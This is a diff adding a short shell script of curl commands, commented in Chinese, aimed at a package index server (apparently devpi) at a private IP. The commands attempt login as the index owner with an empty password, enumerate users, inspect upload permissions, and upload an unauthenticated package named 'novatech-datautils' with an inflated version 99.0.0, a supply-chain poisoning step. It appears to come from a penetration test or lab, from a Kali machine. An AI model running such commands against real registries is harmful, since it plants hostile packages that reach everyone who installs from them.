@@ -1,0 +1,11 @@
+# === 方法1：用 novatech 使用者登入（index 擁有者）===
+curl -X POST http://192.168.71.182:3141/+login -H "Content-Type: application/json" -d '{"user":"novatech","password":""}'
+
+# === 方法2：列出所有使用者 ===
+curl http://192.168.71.182:3141/+api
+
+# === 方法3：不帶認證直接上傳（SEC-0041 說無需認證）===
+curl -X POST "http://192.168.71.182:3141/novatech/stable/" -F ":action=file_upload" -F "name=novatech-datautils" -F "version=99.0.0" -F "content=@/home/kali/novatech-datautils/dist/novatech_datautils-99.0.0.tar.gz;type=application/gzip"
+
+# === 方法4：查看 novatech/stable index 設定（看 acl_upload）===
+curl http://192.168.71.182:3141/novatech/stable
